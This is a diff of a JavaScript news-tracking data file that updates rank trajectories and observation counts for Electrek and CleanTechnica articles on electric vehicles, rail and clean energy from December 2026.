      "resonance": {
@@ -6382,11 +6513,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
+       6,
        6
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -6442,9 +6574,10 @@ window.DATA = {
        7,
        7,
        7,
+       7,
        7
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -6500,9 +6633,10 @@ window.DATA = {
        8,
        8,
        8,
+       8,
        8
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -6558,9 +6692,10 @@ window.DATA = {
        9,
        9,
        9,
+       9,
        9
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -6617,9 +6752,10 @@ window.DATA = {
        10,
        10,
        10,
+       10,
        10
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -6675,9 +6811,10 @@ window.DATA = {
        11,
        11,
        11,
+       11,
        11
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -6730,15 +6867,15 @@ window.DATA = {
       "label": "steady",
       "points": [
        2,
-       2,
        3,
+       12,
        12,
        12,
        12,
        12,
        12
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797477985
      },
      "resonance": {
@@ -6792,14 +6929,14 @@ window.DATA = {
       "points": [
        8,
        8,
-       8,
+       13,
        13,
        13,
        13,
        13,
        13
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797477985
      },
      "resonance": {
@@ -6853,14 +6990,14 @@ window.DATA = {
       "points": [
        7,
        7,
-       7,
+       14,
        14,
        14,
        14,
        14,
        14
       ],
-      "observations": 14,
+      "observations": 15,
       "first_seen": 1797444224
      },
      "resonance": {
@@ -6914,14 +7051,14 @@ window.DATA = {
       "points": [
        8,
        8,
-       8,
+       15,
        15,
        15,
        15,
        15,
        15
       ],
-      "observations": 16,
+      "observations": 17,
       "first_seen": 1797421620
      },
      "resonance": {
@@ -6975,14 +7112,14 @@ window.DATA = {
       "points": [
        9,
        9,
-       9,
+       16,
        16,
        16,
        16,
        16,
        16
       ],
-      "observations": 21,
+      "observations": 22,
       "first_seen": 1797353838
      },
      "resonance": {
@@ -7036,7 +7173,7 @@ window.DATA = {
       "points": [
        10,
        10,
-       10,
+       17,
        17,
        17,
        17,
@@ -7055,7 +7192,7 @@ window.DATA = {
       "agenda_layers": [
        "media"
       ],
-      "time_windows": 19
+      "time_windows": 18
      }
     }
    ]
@@ -7066,6 +7203,114 @@ window.DATA = {
    "accent": "#fb7185",
    "total": 5,
    "items": [
+    {
+     "title": "France’s new 100-mph electric sleeper trains don’t quit when the cables end",
+     "url": "https://electrek.co/2026/12/19/frances-new-100-mph-electric-sleeper-trains-dont-quit-when-the-cables-end",
+     "time": "12-20 12:52",
+     "ts": 1797742339,
+     "summary": "With massively powerful electric drive motors designed to run on overhead catenary power and switch seamlessly to diesel generators on non-electrified lines, 27 new dual-mode hybrid Stadler Eurodual locomotives ordered through Alpha Trains ",
+     "source": "Electrek",
+     "agenda_layer": "media",
+     "language": "en",
+     "id": "bc86e68164b9",
+     "keywords_zh": [
+      "汽车 / 新能源车"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:bc86e68164b9",
+     "cluster_size": 1,
+     "sources": [
+      "Electrek"
+     ],
+     "languages": [
+      "en"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "Electrek",
+       "title": "France’s new 100-mph electric sleeper trains don’t quit when the cables end",
+       "url": "https://electrek.co/2026/12/19/frances-new-100-mph-electric-sleeper-trains-dont-quit-when-the-cables-end"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       1
+      ],
+      "observations": 1,
+      "first_seen": 1797743570
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "en"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "Volvo Cars offloads factories in Chengdu and Ghent in struggle for survival",
+     "url": "https://electrek.co/2026/12/19/volvo-cars-offloads-factories-in-chengdu-and-ghent-in-struggle-for-survival",
+     "time": "12-20 11:47",
+     "ts": 1797738431,
+     "summary": "Facing down a “critical” existential crisis, Volvo Cars is buying time by transferring control of two major manufacturing facilities to its Chinese partner, Geely, in a pair of restructuring deals valued at a combined $580 million. more…",
+     "source": "Electrek",
+     "agenda_layer": "media",
+     "language": "en",
+     "id": "705d763e1e30",
+     "keywords_zh": [
+      "汽车 / 新能源车"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:705d763e1e30",
+     "cluster_size": 1,
+     "sources": [
+      "Electrek"
+     ],
+     "languages": [
+      "en"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "Electrek",
+       "title": "Volvo Cars offloads factories in Chengdu and Ghent in struggle for survival",
+       "url": "https://electrek.co/2026/12/19/volvo-cars-offloads-factories-in-chengdu-and-ghent-in-struggle-for-survival"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       2
+      ],
+      "observations": 1,
+      "first_seen": 1797743570
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "en"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 1
+     }
+    },
     {
      "title": "Cincinnati, Ohio deploys its first ever battery electric transit bus",
      "url": "https://electrek.co/2026/12/19/cincinnati-ohio-deploys-its-first-ever-battery-electric-transit-bus",
@@ -7101,11 +7346,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
-       1
+       1,
+       3
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -7155,11 +7401,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
-       2
+       2,
+       4
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -7209,11 +7456,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
-       3
+       3,
+       5
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -7263,11 +7511,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
-       4
+       4,
+       6
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -7317,11 +7566,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
-       5
+       5,
+       7
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -7371,12 +7621,13 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        1,
-       6
+       6,
+       8
       ],
-      "observations": 2,
+      "observations": 3,
       "first_seen": 1797686402
      },
      "resonance": {
@@ -7426,13 +7677,14 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        1,
        2,
-       7
+       7,
+       9
       ],
-      "observations": 3,
+      "observations": 4,
       "first_seen": 1797673251
      },
      "resonance": {
@@ -7482,13 +7734,14 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        2,
        3,
-       8
+       8,
+       10
       ],
-      "observations": 3,
+      "observations": 4,
       "first_seen": 1797673251
      },
      "resonance": {
@@ -7538,131 +7791,16 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        1,
        1,
        3,
        4,
-       9
-      ],
-      "observations": 5,
-      "first_seen": 1797647378
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "en"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 4
-     }
-    },
-    {
-     "title": "Santa gets a new Benz, big trucks get funded, and HD charging with Greenlane",
-     "url": "https://electrek.co/2026/12/18/santa-gets-a-new-benz-big-trucks-get-funded-and-hd-charging-with-greenlane",
-     "time": "12-19 06:37",
-     "ts": 1797633455,
-     "summary": "On today’s snow-capped episode of Quick Charge, we check out Santa’s new, 800 hp Mercedes-Benz, ZET Scale’s plans to put 2,500 new Tesla electric semi trucks on the road, and talk about how to charge them with Greenlane CEO Patrick MacDonal",
-     "source": "Electrek",
-     "agenda_layer": "media",
-     "language": "en",
-     "id": "4b3e7cc7cd01",
-     "keywords_zh": [
-      "汽车 / 新能源车"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:4b3e7cc7cd01",
-     "cluster_size": 1,
-     "sources": [
-      "Electrek"
-     ],
-     "languages": [
-      "en"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "Electrek",
-       "title": "Santa gets a new Benz, big trucks get funded, and HD charging with Greenlane",
-       "url": "https://electrek.co/2026/12/18/santa-gets-a-new-benz-big-trucks-get-funded-and-hd-charging-with-greenlane"
-      }
-     ],
-     "trajectory": {
-      "label": "decay",
-      "points": [
-       2,
-       2,
-       4,
-       5,
-       10
-      ],
-      "observations": 5,
-      "first_seen": 1797647378
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "en"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 4
-     }
-    },
-    {
-     "title": "BMW drops another gas car as its Neue Klasse EVs roll out",
-     "url": "https://electrek.co/2026/12/18/bmw-drops-another-gas-car-neue-klasse-evs-roll-out",
-     "time": "12-19 05:41",
-     "ts": 1797630080,
-     "summary": "BMW is making more changes to its lineup as it prepares for a new generation of vehicles, with another gas-powered model now being phased out. more…",
-     "source": "Electrek",
-     "agenda_layer": "media",
-     "language": "en",
-     "id": "5a7267001488",
-     "keywords_zh": [
-      "汽车 / 新能源车"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:5a7267001488",
-     "cluster_size": 1,
-     "sources": [
-      "Electrek"
-     ],
-     "languages": [
-      "en"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "Electrek",
-       "title": "BMW drops another gas car as its Neue Klasse EVs roll out",
-       "url": "https://electrek.co/2026/12/18/bmw-drops-another-gas-car-neue-klasse-evs-roll-out"
-      }
-     ],
-     "trajectory": {
-      "label": "decay",
-      "points": [
-       3,
-       3,
-       5,
-       6,
+       9,
        11
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -7712,15 +7850,16 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        6,
        6,
        8,
        9,
+       12,
        12
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -7777,9 +7916,10 @@ window.DATA = {
        8,
        10,
        11,
+       13,
        13
       ],
-      "observations": 6,
+      "observations": 7,
       "first_seen": 1797602329
      },
      "resonance": {
@@ -7836,9 +7976,10 @@ window.DATA = {
        9,
        11,
        12,
+       14,
        14
       ],
-      "observations": 6,
+      "observations": 7,
       "first_seen": 1797602329
      },
      "resonance": {
@@ -7895,9 +8036,10 @@ window.DATA = {
        10,
        12,
        13,
+       15,
        15
       ],
-      "observations": 6,
+      "observations": 7,
       "first_seen": 1797602329
      },
      "resonance": {
@@ -7954,9 +8096,10 @@ window.DATA = {
        11,
        13,
        14,
+       16,
        16
       ],
-      "observations": 6,
+      "observations": 7,
       "first_seen": 1797602329
      },
      "resonance": {
@@ -8009,13 +8152,13 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       10,
        7,
        6,
        12,
        12,
        14,
        15,
+       17,
        17
       ],
       "observations": 24,
@@ -8030,7 +8173,7 @@ window.DATA = {
       "agenda_layers": [
        "media"
       ],
-      "time_windows": 19
+      "time_windows": 18
      }
     },
     {
@@ -8076,9 +8219,10 @@ window.DATA = {
        14,
        16,
        17,
+       18,
        18
       ],
-      "observations": 7,
+      "observations": 8,
       "first_seen": 1797588349
      },
      "resonance": {
@@ -8130,16 +8274,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       41,
        55,
        62,
        19,
        19,
        19,
        19,
+       19,
        19
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -8196,9 +8340,10 @@ window.DATA = {
        20,
        20,
        20,
+       20,
        20
       ],
-      "observations": 6,
+      "observations": 7,
       "first_seen": 1797602329
      },
      "resonance": {
@@ -8250,16 +8395,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       48,
        62,
        66,
        21,
        21,
        21,
        21,
+       21,
        21
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -8312,7 +8457,7 @@ window.DATA = {
       "label": "steady",
       "points": [
        21,
-       21,
+       22,
        22,
        22,
        22,
@@ -8320,7 +8465,7 @@ window.DATA = {
        22,
        22
       ],
-      "observations": 13,
+      "observations": 14,
       "first_seen": 1797477985
      },
      "resonance": {
@@ -8381,7 +8526,7 @@ window.DATA = {
        23,
        23
       ],
-      "observations": 10,
+      "observations": 11,
       "first_seen": 1797517596
      },
      "resonance": {
@@ -8442,7 +8587,7 @@ window.DATA = {
        24,
        24
       ],
-      "observations": 15,
+      "observations": 16,
       "first_seen": 1797432967
      },
      "resonance": {
@@ -8503,7 +8648,7 @@ window.DATA = {
        25,
        25
       ],
-      "observations": 15,
+      "observations": 16,
       "first_seen": 1797432967
      },
      "resonance": {
@@ -8564,7 +8709,7 @@ window.DATA = {
        26,
        26
       ],
-      "observations": 20,
+      "observations": 21,
       "first_seen": 1797363397
      },
      "resonance": {
@@ -8626,7 +8771,7 @@ window.DATA = {
        27,
        27
       ],
-      "observations": 21,
+      "observations": 22,
       "first_seen": 1797353838
      },
      "resonance": {
@@ -8687,7 +8832,7 @@ window.DATA = {
        28,
        28
       ],
-      "observations": 21,
+      "observations": 22,
       "first_seen": 1797353838
      },
      "resonance": {
@@ -8748,7 +8893,7 @@ window.DATA = {
        29,
        29
       ],
-      "observations": 22,
+      "observations": 23,
       "first_seen": 1797306274
      },
      "resonance": {
@@ -8834,6 +8979,114 @@ window.DATA = {
    "total": 9,
    "items": [
     {
+     "title": "XPENG P7: An Almost Perfect EV That US Politicians Won’t Let You Buy",
+     "url": "https://cleantechnica.com/2026/12/19/xpeng-p7-an-almost-perfect-ev-that-us-politicians-wont-let-you-buy",
+     "time": "12-20 11:41",
+     "ts": 1797738076,
+     "summary": "At Auto Guangzhou, XPENG announced that the next P7 is coming to Europe. A few days prior, I had a chance to drive it. I had previously driven the P7 in Beijing, but the most recent drive reinforced my initial impressions and made me want i",
+     "source": "CleanTechnica",
+     "agenda_layer": "media",
+     "language": "en",
+     "id": "2928f7ba661d",
+     "keywords_zh": [
+      "新能源汽车"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:2928f7ba661d",
+     "cluster_size": 1,
+     "sources": [
+      "CleanTechnica"
+     ],
+     "languages": [
+      "en"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "CleanTechnica",
+       "title": "XPENG P7: An Almost Perfect EV That US Politicians Won’t Let You Buy",
+       "url": "https://cleantechnica.com/2026/12/19/xpeng-p7-an-almost-perfect-ev-that-us-politicians-wont-let-you-buy"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       1
+      ],
+      "observations": 1,
+      "first_seen": 1797743570
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "en"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
+     "title": "Hyundai Motor Group to Donate Battery Research Equipment to Support Joint Research at IIT Bombay and IIT Madras",
+     "url": "https://cleantechnica.com/2026/12/19/hyundai-motor-group-to-donate-battery-research-equipment-to-support-joint-research-at-iit-bombay-and-iit-madras",
+     "time": "12-20 10:41",
+     "ts": 1797734480,
+     "summary": "Agreement signed to donate 25 items of equipment, including charge-discharge testers, environmental chambers and chillers Hyundai CoE Mobility Innovation Ideathon final held, with Eye-20 of IIT Hyderabad named grand prize winner Research Sy",
+     "source": "CleanTechnica",
+     "agenda_layer": "media",
+     "language": "en",
+     "id": "8040de8e1298",
+     "keywords_zh": [
+      "能源 / 新能源"
+     ],
+     "event_type": "",
+     "related_assets": [],
+     "relevance_score": 0,
+     "topic_id": "story:8040de8e1298",
+     "cluster_size": 1,
+     "sources": [
+      "CleanTechnica"
+     ],
+     "languages": [
+      "en"
+     ],
+     "agenda_layers": [
+      "media"
+     ],
+     "cluster_urls": [
+      {
+       "source": "CleanTechnica",
+       "title": "Hyundai Motor Group to Donate Battery Research Equipment to Support Joint Research at IIT Bombay and IIT Madras",
+       "url": "https://cleantechnica.com/2026/12/19/hyundai-motor-group-to-donate-battery-research-equipment-to-support-joint-research-at-iit-bombay-and-iit-madras"
+      }
+     ],
+     "trajectory": {
+      "label": "new",
+      "points": [
+       2
+      ],
+      "observations": 1,
+      "first_seen": 1797743570
+     },
+     "resonance": {
+      "confirmed": false,
+      "source_count": 1,
+      "languages": [
+       "en"
+      ],
+      "agenda_layers": [
+       "media"
+      ],
+      "time_windows": 1
+     }
+    },
+    {
      "title": "AI Über Alles (Conquers All)",
      "url": "https://cleantechnica.com/2026/12/19/ai-uber-alles-conquers-all",
      "time": "12-20 09:22",
@@ -8868,11 +9121,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
-       1
+       1,
+       3
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -8922,11 +9176,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
-       2
+       2,
+       4
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -8976,11 +9231,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
-       3
+       3,
+       5
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -9030,11 +9286,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
-       4
+       4,
+       6
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -9084,11 +9341,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
-       5
+       5,
+       7
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -9138,11 +9396,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
-       6
+       6,
+       8
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -9192,11 +9451,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
-       7
+       7,
+       9
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -9246,11 +9506,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
-       8
+       8,
+       10
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -9300,65 +9561,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
-       9
+       9,
+       11
       ],
-      "observations": 1,
-      "first_seen": 1797732695
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "en"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 1
-     }
-    },
-    {
-     "title": "Japan Wants to Beam Solar Power From Orbit. It’s Already Curtailing 2.5 TWh on Earth.",
-     "url": "https://cleantechnica.com/2026/12/19/japan-wants-to-beam-solar-power-from-orbit-its-already-curtailing-2-5-twh-on-earth",
-     "time": "12-19 22:45",
-     "ts": 1797691532,
-     "summary": "Japan is preparing a satellite experiment that may recover milliwatts of solar electricity on the ground. In the first eleven months of 2026, the country also curtailed 2.5 TWh of solar generation available from panels already installed on ",
-     "source": "CleanTechnica",
-     "agenda_layer": "media",
-     "language": "en",
-     "id": "cc2ee903a6f8",
-     "keywords_zh": [
-      "能源 / 新能源"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:cc2ee903a6f8",
-     "cluster_size": 1,
-     "sources": [
-      "CleanTechnica"
-     ],
-     "languages": [
-      "en"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "CleanTechnica",
-       "title": "Japan Wants to Beam Solar Power From Orbit. It’s Already Curtailing 2.5 TWh on Earth.",
-       "url": "https://cleantechnica.com/2026/12/19/japan-wants-to-beam-solar-power-from-orbit-its-already-curtailing-2-5-twh-on-earth"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       10
-      ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -9408,13 +9616,14 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        1,
        1,
-       11
+       11,
+       12
       ],
-      "observations": 3,
+      "observations": 4,
       "first_seen": 1797673251
      },
      "resonance": {
@@ -9464,13 +9673,14 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        2,
        2,
-       12
+       12,
+       13
       ],
-      "observations": 3,
+      "observations": 4,
       "first_seen": 1797673251
      },
      "resonance": {
@@ -9520,13 +9730,14 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        3,
        3,
-       13
+       13,
+       14
       ],
-      "observations": 3,
+      "observations": 4,
       "first_seen": 1797673251
      },
      "resonance": {
@@ -9576,13 +9787,14 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        4,
        4,
-       14
+       14,
+       15
       ],
-      "observations": 3,
+      "observations": 4,
       "first_seen": 1797673251
      },
      "resonance": {
@@ -9632,13 +9844,14 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        5,
        5,
-       15
+       15,
+       16
       ],
-      "observations": 3,
+      "observations": 4,
       "first_seen": 1797673251
      },
      "resonance": {
@@ -9688,13 +9901,14 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        6,
        6,
-       16
+       16,
+       17
       ],
-      "observations": 3,
+      "observations": 4,
       "first_seen": 1797673251
      },
      "resonance": {
@@ -9707,63 +9921,6 @@ window.DATA = {
        "industry"
       ],
       "time_windows": 3
-     }
-    },
-    {
-     "title": "E‑bike & E‑scooter Injuries in Children Rising Sharply Across the US — New Research",
-     "url": "https://cleantechnica.com/2026/12/18/e-bike-e-scooter-injuries-in-children-rising-sharply-across-the-us-new-research",
-     "time": "12-19 12:12",
-     "ts": 1797653555,
-     "summary": "Injuries from electric bicycles and scooters among children are rising at an alarming rate. That’s the main finding from our newly published research in the Journal of American Medical Association. Using electronic health records from six m",
-     "source": "CleanTechnica",
-     "agenda_layer": "media",
-     "language": "en",
-     "id": "cf4f2b7dbf8d",
-     "keywords_zh": [
-      "能源 / 新能源"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:cf4f2b7dbf8d",
-     "cluster_size": 1,
-     "sources": [
-      "CleanTechnica"
-     ],
-     "languages": [
-      "en"
-     ],
-     "agenda_layers": [
-      "media"
-     ],
-     "cluster_urls": [
-      {
-       "source": "CleanTechnica",
-       "title": "E‑bike & E‑scooter Injuries in Children Rising Sharply Across the US — New Research",
-       "url": "https://cleantechnica.com/2026/12/18/e-bike-e-scooter-injuries-in-children-rising-sharply-across-the-us-new-research"
-      }
-     ],
-     "trajectory": {
-      "label": "decay",
-      "points": [
-       2,
-       7,
-       7,
-       17
-      ],
-      "observations": 4,
-      "first_seen": 1797657763
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "en"
-      ],
-      "agenda_layers": [
-       "media"
-      ],
-      "time_windows": 4
      }
     },
     {
@@ -9801,15 +9958,16 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        6,
        8,
        13,
        13,
+       18,
        18
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -9865,9 +10023,10 @@ window.DATA = {
        14,
        19,
        19,
+       19,
        19
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -9923,9 +10082,10 @@ window.DATA = {
        15,
        20,
        20,
+       20,
        20
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -9981,9 +10141,10 @@ window.DATA = {
        17,
        21,
        21,
+       21,
        21
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -10038,9 +10199,10 @@ window.DATA = {
        19,
        22,
        22,
+       22,
        22
       ],
-      "observations": 4,
+      "observations": 5,
       "first_seen": 1797657763
      },
      "resonance": {
@@ -10096,9 +10258,10 @@ window.DATA = {
        20,
        23,
        23,
+       23,
        23
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -10155,9 +10318,10 @@ window.DATA = {
        24,
        24,
        24,
+       24,
        24
       ],
-      "observations": 6,
+      "observations": 7,
       "first_seen": 1797602329
      },
      "resonance": {
@@ -10215,9 +10379,10 @@ window.DATA = {
        25,
        25,
        25,
+       25,
        25
       ],
-      "observations": 7,
+      "observations": 8,
       "first_seen": 1797588349
      },
      "resonance": {
@@ -10274,9 +10439,10 @@ window.DATA = {
        26,
        26,
        26,
+       26,
        26
       ],
-      "observations": 6,
+      "observations": 7,
       "first_seen": 1797602329
      },
      "resonance": {
@@ -10333,9 +10499,10 @@ window.DATA = {
        27,
        27,
        27,
+       27,
        27
       ],
-      "observations": 6,
+      "observations": 7,
       "first_seen": 1797602329
      },
      "resonance": {
@@ -10392,9 +10559,10 @@ window.DATA = {
        28,
        28,
        28,
+       28,
        28
       ],
-      "observations": 6,
+      "observations": 7,
       "first_seen": 1797602329
      },
      "resonance": {
@@ -10452,9 +10620,10 @@ window.DATA = {
        29,
        29,
        29,
+       29,
        29
       ],
-      "observations": 7,
+      "observations": 8,
       "first_seen": 1797588349
      },
      "resonance": {
@@ -10512,9 +10681,10 @@ window.DATA = {
        30,
        30,
        30,
+       30,
        30
       ],
-      "observations": 7,
+      "observations": 8,
       "first_seen": 1797588349
      },
      "resonance": {
@@ -10572,9 +10742,10 @@ window.DATA = {
        31,
        31,
        31,
+       31,
        31
       ],
-      "observations": 7,
+      "observations": 8,
       "first_seen": 1797588349
      },
      "resonance": {
@@ -10632,9 +10803,10 @@ window.DATA = {
        32,
        32,
        32,
+       32,
        32
       ],
-      "observations": 7,
+      "observations": 8,
       "first_seen": 1797588349
      },
      "resonance": {
@@ -10693,9 +10865,10 @@ window.DATA = {
        33,
        33,
        33,
+       33,
        33
       ],
-      "observations": 7,
+      "observations": 8,
       "first_seen": 1797588349
      },
      "resonance": {
@@ -10747,16 +10920,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       12,
        25,
        29,
        34,
        34,
        34,
        34,
+       34,
        34
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -10808,16 +10981,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       15,
        26,
        30,
        35,
        35,
        35,
        35,
+       35,
        35
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -10873,9 +11046,10 @@ window.DATA = {
        36,
        36,
        36,
+       36,
        36
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -10927,16 +11101,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       16,
        27,
        31,
        37,
        37,
        37,
        37,
+       37,
        37
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -10988,16 +11162,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       17,
        28,
        32,
        38,
        38,
        38,
        38,
+       38,
        38
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -11049,16 +11223,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       18,
        29,
        33,
        39,
        39,
        39,
        39,
+       39,
        39
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -11114,9 +11288,10 @@ window.DATA = {
        40,
        40,
        40,
